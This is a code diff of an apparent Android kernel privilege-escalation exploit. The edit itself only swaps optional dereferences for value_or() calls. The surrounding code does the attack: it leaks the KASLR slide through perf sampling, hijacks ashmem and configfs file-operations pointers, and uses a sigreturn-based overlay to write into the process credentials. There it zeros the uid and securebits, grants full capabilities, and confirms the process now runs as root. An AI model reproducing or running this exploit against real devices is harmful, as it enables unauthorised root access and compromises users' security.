@@ -75,32 +75,44 @@ namespace lsprivilege::route::sigreturn_stack {
 
         bool layout_valid(const profile::SigreturnLayout &layout) noexcept {
             if (!layout_complete(layout)) return false;
-            if (*layout.waiter_shift < 0 || *layout.waiter_shift >= 64) return false;
-            const int32_t waiter_off = *layout.waiter_off;
+            /* value_or keeps the optional access explicit for clang-tidy; the
+             * layout_complete gate above rejects every absent field. */
+            const int32_t waiter_shift = layout.waiter_shift.value_or(-1);
+            if (waiter_shift < 0 || waiter_shift >= 64) return false;
+            const int32_t waiter_off = layout.waiter_off.value_or(-1);
             if (waiter_off < 0 ||
                 static_cast<size_t>(waiter_off) + 0x50 > kOverlayBytes) {
                 return false;
             }
-            if (*layout.probe_low >= *layout.probe_high) return false;
-            if (*layout.cred_uid_off > 0x1000 ||
-                *layout.cred_securebits_off > 0x1000 ||
-                *layout.cred_caps_off > 0x1000 ||
-                (layout.cred_security_off && *layout.cred_security_off > 0x1000)) {
+            if (layout.probe_low.value_or(UINT64_MAX) >= layout.probe_high.value_or(0)) {
                 return false;
             }
-            if (*layout.caps_slots < 1 || *layout.caps_slots > 5) return false;
-            if (*layout.futex_wake_size == 0 || *layout.futex_wake_size > 0x1000) return false;
-            const uint64_t align = *layout.kaslr_align;
+            if (layout.cred_uid_off.value_or(UINT32_MAX) > 0x1000 ||
+                layout.cred_securebits_off.value_or(UINT32_MAX) > 0x1000 ||
+                layout.cred_caps_off.value_or(UINT32_MAX) > 0x1000 ||
+                layout.cred_security_off.value_or(0) > 0x1000) {
+                return false;
+            }
+            const uint32_t caps_slots = layout.caps_slots.value_or(0);
+            if (caps_slots < 1 || caps_slots > 5) return false;
+            const uint32_t wake_size = layout.futex_wake_size.value_or(0);
+            if (wake_size == 0 || wake_size > 0x1000) return false;
+            const uint64_t align = layout.kaslr_align.value_or(0);
             if (align < 0x1000 || (align & (align - 1)) != 0) return false;
-            return *layout.rt_sigreturn_off != 0 && *layout.holder_get_fd_set_off != 0 &&
-                   *layout.holder_core_select_off != 0 &&
-                   *layout.holder_do_select_off != 0 && *layout.ashmem_misc_fops != 0 &&
-                   *layout.ashmem_fops != 0 && *layout.futex_wake_off != 0 &&
-                   *layout.configfs_read_off != 0 && *layout.configfs_write_off != 0 &&
-                   *layout.ashmem_ioctl_off != 0 && *layout.ashmem_compat_ioctl_off != 0 &&
-                   *layout.ashmem_mmap_off != 0 && *layout.ashmem_open_off != 0 &&
-                   *layout.ashmem_release_off != 0 && *layout.noop_llseek_off != 0 &&
-                   *layout.generic_splice_read_off != 0;
+            const auto nonzero = [](const std::optional<uint64_t> &value) {
+                return value.value_or(0) != 0;
+            };
+            return nonzero(layout.rt_sigreturn_off) &&
+                   nonzero(layout.holder_get_fd_set_off) &&
+                   nonzero(layout.holder_core_select_off) &&
+                   nonzero(layout.holder_do_select_off) &&
+                   nonzero(layout.ashmem_misc_fops) && nonzero(layout.ashmem_fops) &&
+                   nonzero(layout.futex_wake_off) && nonzero(layout.configfs_read_off) &&
+                   nonzero(layout.configfs_write_off) && nonzero(layout.ashmem_ioctl_off) &&
+                   nonzero(layout.ashmem_compat_ioctl_off) &&
+                   nonzero(layout.ashmem_mmap_off) && nonzero(layout.ashmem_open_off) &&
+                   nonzero(layout.ashmem_release_off) && nonzero(layout.noop_llseek_off) &&
+                   nonzero(layout.generic_splice_read_off);
         }
     } // namespace
 
@@ -307,14 +319,20 @@ namespace lsprivilege::route::sigreturn_stack {
             FD_ZERO(&sets->out);
             FD_ZERO(&sets->ex);
             uint64_t words[kHolderWords] = {};
-            words[kFopsWordRead] = text_addr(*state().layout.configfs_read_off);
-            words[kFopsWordWrite] = text_addr(*state().layout.configfs_write_off);
-            words[kFopsWordIoctl] = text_addr(*state().layout.ashmem_ioctl_off);
+            words[kFopsWordRead] =
+                    text_addr(state().layout.configfs_read_off.value_or(0));
+            words[kFopsWordWrite] =
+                    text_addr(state().layout.configfs_write_off.value_or(0));
+            words[kFopsWordIoctl] =
+                    text_addr(state().layout.ashmem_ioctl_off.value_or(0));
             words[kFopsWordCompatIoctl] =
-                    text_addr(*state().layout.ashmem_compat_ioctl_off);
-            words[kFopsWordMmap] = text_addr(*state().layout.ashmem_mmap_off);
-            words[kFopsWordOpen] = text_addr(*state().layout.ashmem_open_off);
-            words[kFopsWordRelease] = text_addr(*state().layout.ashmem_release_off);
+                    text_addr(state().layout.ashmem_compat_ioctl_off.value_or(0));
+            words[kFopsWordMmap] =
+                    text_addr(state().layout.ashmem_mmap_off.value_or(0));
+            words[kFopsWordOpen] =
+                    text_addr(state().layout.ashmem_open_off.value_or(0));
+            words[kFopsWordRelease] =
+                    text_addr(state().layout.ashmem_release_off.value_or(0));
             for (int32_t word = 0; word < kHolderWords; word++) {
                 fd_set *set = word < kHolderWordsPerSet
                                   ? &sets->in
@@ -462,9 +480,9 @@ namespace lsprivilege::route::sigreturn_stack {
                     uintptr_t c = 0;
                     const uintptr_t sp = sample.regs[31];
                     const uintptr_t x19 = sample.regs[19];
-                    const uintptr_t gf = text_addr(*state().layout.holder_get_fd_set_off);
-                    const uintptr_t cs = text_addr(*state().layout.holder_core_select_off);
-                    const uintptr_t ds = text_addr(*state().layout.holder_do_select_off);
+                    const uintptr_t gf = text_addr(state().layout.holder_get_fd_set_off.value_or(0));
+                    const uintptr_t cs = text_addr(state().layout.holder_core_select_off.value_or(0));
+                    const uintptr_t ds = text_addr(state().layout.holder_do_select_off.value_or(0));
                     if (sample.ip >= gf && sample.ip < gf + 0xe0) {
                         c = x19;
                     } else if (sample.ip >= cs + 0x20 && sample.ip < cs + 0x208) {
@@ -599,8 +617,8 @@ namespace lsprivilege::route::sigreturn_stack {
             char *p = sampler.data + (tail & (sampler.data_size - 1));
             char *end = p + used;
             uintptr_t base = 0;
-            const uintptr_t low = text_addr(*state().layout.probe_low);
-            const uintptr_t high = text_addr(*state().layout.probe_high);
+            const uintptr_t low = text_addr(state().layout.probe_low.value_or(0));
+            const uintptr_t high = text_addr(state().layout.probe_high.value_or(0));
             PerfSample sample{};
             size_t regs_n = 0;
             int32_t samples = 0;
@@ -619,7 +637,7 @@ namespace lsprivilege::route::sigreturn_stack {
         }
 
         void build_overlay(uintptr_t base, uintptr_t value, uintptr_t target) {
-            const int32_t waiter_off = *state().layout.waiter_off;
+            const int32_t waiter_off = state().layout.waiter_off.value_or(-1);
             if (waiter_off < 0 || static_cast<size_t>(waiter_off) + 0x50 > kOverlayBytes)
                 return;
             unsigned char *p = state().overlay;
@@ -777,7 +795,7 @@ namespace lsprivilege::route::sigreturn_stack {
                 break;
             }
             if (fd < 0) return false;
-            const uint64_t noop = text_addr(*state().layout.noop_llseek_off);
+            const uint64_t noop = text_addr(state().layout.noop_llseek_off.value_or(0));
             (void) write_bytes(fd, state().holder_table.load() +
                                         static_cast<uintptr_t>(kFopsWordLlseek * 8),
                                &noop, sizeof(noop));
@@ -804,8 +822,8 @@ namespace lsprivilege::route::sigreturn_stack {
                 pr_error("sigreturn stack-base probe failed\n");
                 return false;
             }
-            const uintptr_t misc = image_alias(*state().layout.ashmem_misc_fops);
-            const uintptr_t real = image_alias(*state().layout.ashmem_fops);
+            const uintptr_t misc = image_alias(state().layout.ashmem_misc_fops.value_or(0));
+            const uintptr_t real = image_alias(state().layout.ashmem_fops.value_or(0));
             int32_t calls = 0;
             int32_t successes = 0;
             for (int32_t attempt = 1; attempt <= kSigreturnAttempts; attempt++) {
@@ -867,19 +885,19 @@ namespace lsprivilege::route::sigreturn_stack {
                     return false;
                 }
                 uint8_t zero_uid[32]{};
-                if (!write_bytes(fd, cred + *state().layout.cred_uid_off, zero_uid,
+                if (!write_bytes(fd, cred + state().layout.cred_uid_off.value_or(0), zero_uid,
                                  sizeof(zero_uid))) {
                     return false;
                 }
                 const uint32_t zero_secbits = 0;
-                if (!write_bytes(fd, cred + *state().layout.cred_securebits_off,
+                if (!write_bytes(fd, cred + state().layout.cred_securebits_off.value_or(0),
                                  &zero_secbits, sizeof(zero_secbits))) {
                     return false;
                 }
                 const uint64_t full = ~0ULL;
-                const uint32_t slots = *state().layout.caps_slots;
+                const uint32_t slots = state().layout.caps_slots.value_or(0);
                 for (uint32_t i = 0; i < slots && i < 5; i++) {
-                    if (!write_bytes(fd, cred + *state().layout.cred_caps_off +
+                    if (!write_bytes(fd, cred + state().layout.cred_caps_off.value_or(0) +
                                              8 + static_cast<uintptr_t>(i) * 8,
                                      &full, sizeof(full))) {
                         return false;
@@ -887,7 +905,7 @@ namespace lsprivilege::route::sigreturn_stack {
                 }
                 uint32_t uid = 1;
                 const ssize_t uid_read =
-                        configfs_read_once(fd, cred + *state().layout.cred_uid_off, &uid,
+                        configfs_read_once(fd, cred + state().layout.cred_uid_off.value_or(0), &uid,
                                            sizeof(uid));
                 if (uid_read != static_cast<ssize_t>(sizeof(uid)) || uid != 0) {
                     return false;
@@ -1036,9 +1054,9 @@ namespace lsprivilege::route::sigreturn_stack {
         const sigreturn::SlideLeakConfig config{
             .image_text_base = static_cast<uintptr_t>(
                 session.profile.image_text_base(kernel::KIMAGE_TEXT_BASE)),
-            .futex_wake_off = *layout.futex_wake_off,
-            .futex_wake_size = *layout.futex_wake_size,
-            .kaslr_align = *layout.kaslr_align,
+            .futex_wake_off = layout.futex_wake_off.value_or(0),
+            .futex_wake_size = layout.futex_wake_size.value_or(0),
+            .kaslr_align = layout.kaslr_align.value_or(0),
         };
         const std::optional<uintptr_t> slide = sigreturn::leak_kaslr_slide(config);
         if (!slide) {
